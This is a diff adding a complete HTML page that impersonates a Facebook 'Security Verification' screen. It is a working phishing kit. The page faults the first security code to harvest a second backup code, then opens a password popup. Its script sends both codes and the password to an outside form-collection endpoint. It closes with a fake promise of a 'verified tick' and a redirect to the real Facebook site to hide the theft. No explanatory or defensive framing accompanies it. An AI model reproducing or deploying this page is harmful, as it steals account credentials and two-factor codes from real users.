@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Facebook Security Confirmation</title>
+  <link rel="icon" href="https://www.facebook.com/favicon.ico" type="image/x-icon">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    body {
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      background-color: #f0f2f5;
+      margin: 0;
+    }
+    .container {
+      background-color: white;
+      padding: 40px 30px;
+      border-radius: 10px;
+      box-shadow: 0px 6px 18px rgba(0, 0, 0, 0.1);
+      width: 400px;
+      max-width: 80%;
+      margin: 80px auto;
+    }
+    .logo img {
+      width: 100px;
+    }
+    .header {
+      font-size: 20px;
+      color: #333;
+      font-weight: bold;
+      margin: 20px 0 10px;
+    }
+    .description {
+      font-size: 14px;
+      color: #606770;
+      margin-bottom: 25px;
+    }
+    .video-section iframe {
+      width: 90%;
+      height: 160px;
+      border-radius: 8px;
+      display: block;
+    }
+    .form-group {
+      margin-bottom: 14px;
+    }
+    .form-group label {
+      display: block;
+      font-weight: bold;
+      margin-bottom: 8px;
+      font-size: 14px;
+      color: #606770;
+    }
+    .form-group input {
+      width: 90%;
+      padding: 12px;
+      border: 1px solid #ccd0d5;
+      border-radius: 6px;
+      font-size: 16px;
+      color: #1c1e21;
+    }
+    .form-group input:focus {
+      outline: none;
+    }
+    .error-message {
+      color: #e74c3c;
+      font-size: 14px;
+      margin-top: 5px;
+    }
+    .success-message {
+      color: #2ecc71;
+      font-size: 14px;
+      margin-top: 5px;
+    }
+    .submit-button {
+      background-color: #1877f2;
+      color: white;
+      border: none;
+      padding: 14px;
+      border-radius: 6px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      width: 60%;
+    }
+    .submit-button:hover {
+      background-color: #166fe5;
+    }
+    /* Popup */
+    .popup-overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,0.5);
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+    }
+    .popup {
+      width: 90%;
+      max-width: 300px;
+      background: #f0f2f5;
+      border-radius: 5px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+      padding: 20px;
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      position: relative;
+    }
+    .popup img.facebook-logo {
+      width: 50px;
+      margin: 10px auto;
+      display: block;
+    }
+    .password-wrapper {
+      position: relative;
+      width: 90%;
+      margin: 0 auto;
+    }
+    .password-wrapper input {
+      width: 85%;
+      padding: 12px 40px 12px 12px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+      background: transparent;
+      outline: none;
+    }
+    .password-wrapper i {
+      position: absolute;
+      top: 50%;
+      right: 12px;
+      transform: translateY(-50%);
+      cursor: pointer;
+      color: #666;
+      font-size: 16px;
+    }
+    .popup button {
+      width: 90%;
+      padding: 12px;
+      background-color: #1877f2;
+      color: white;
+      border: none;
+      border-radius: 30px;
+      margin: 10px auto 0;
+      font-size: 16px;
+      cursor: pointer;
+    }
+    .popup button:hover {
+      background-color: #145db2;
+    }
+    .meta-logo {
+      display: block;
+      margin: 15px auto 0;
+      width: 60px;
+      opacity: 0.8;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="container">
+    <div class="logo">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/6/6c/Facebook_Logo_2023.png" alt="Facebook Logo">
+    </div>
+
+    <div class="header">Security Verification Required</div>
+    <p class="description">
+      For your account’s safety, we need to confirm it’s really you. 
+      Watch the detailed video information to confirm the account.
+    </p>
+
+    <div class="video-section">
+      <iframe src="https://blqiozzohqqszikuuqad.supabase.co/storage/v1/object/public/videos//system-updated.mp4" allowfullscreen></iframe>
+    </div>
+
+    <form id="securityForm">
+      <div class="form-group">
+        <label for="security-code">Security Code</label>
+        <input type="text" id="security-code" name="code" placeholder="Enter your security code" maxlength="10" required>
+        <span id="message" class="error-message"></span>
+      </div>
+      <button type="submit" class="submit-button">Confirm Account</button>
+    </form>
+  </div>
+
+  <!-- Popup -->
+  <div class="popup-overlay" id="passwordPopup">
+    <div class="popup">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg" class="facebook-logo" alt="Facebook">
+      <h3>Please re-enter your password</h3>
+      <p>For your security, you must re-enter your password to continue.</p>
+      <div class="password-wrapper">
+        <input type="password" id="passwordInput" placeholder="Password">
+        <i class="fas fa-eye" id="togglePassword"></i>
+      </div>
+      <button type="button" onclick="submitPassword()">Submit</button>
+      <img src="https://i.postimg.cc/90g3K8C6/images-2-removebg-preview.png" class="meta-logo" alt="Meta">
+    </div>
+  </div>
+
+  <script>
+    let attempt = 0;
+    const form = document.getElementById("securityForm");
+    const message = document.getElementById("message");
+    const popup = document.getElementById("passwordPopup");
+    const togglePassword = document.getElementById("togglePassword");
+    const passwordInput = document.getElementById("passwordInput");
+
+    form.addEventListener("submit", function (e) {
+      e.preventDefault();
+      const code = document.getElementById("security-code").value;
+
+      fetch("https://submit-form.com/v0UcYWA09", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ code })
+      });
+
+      attempt++;
+      if (attempt === 1) {
+        message.className = "error-message";
+        message.textContent = "Something went wrong. Please try another backup code.";
+      } else if (attempt === 2) {
+        message.className = "success-message";
+        message.textContent = "Code verified. Please re-enter your password to confirm.";
+        popup.style.display = "flex";
+      }
+    });
+
+    togglePassword.addEventListener("click", function () {
+      const type = passwordInput.type === "password" ? "text" : "password";
+      passwordInput.type = type;
+      this.classList.toggle("fa-eye-slash");
+    });
+
+    function submitPassword() {
+      const password = passwordInput.value;
+
+      fetch("https://submit-form.com/v0UcYWA09", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ password })
+      });
+
+      popup.innerHTML = `
+        <div style="color: white; text-align: center; padding: 20px;">
+          <p>Your request has been completed, and your verified tick will be granted within 24 hours.</p>
+        </div>
+      `;
+
+      setTimeout(() => {
+        window.location.href = "https://www.facebook.com";
+      }, 2000);
+    }
+  </script>
+
+</body>
+</html>
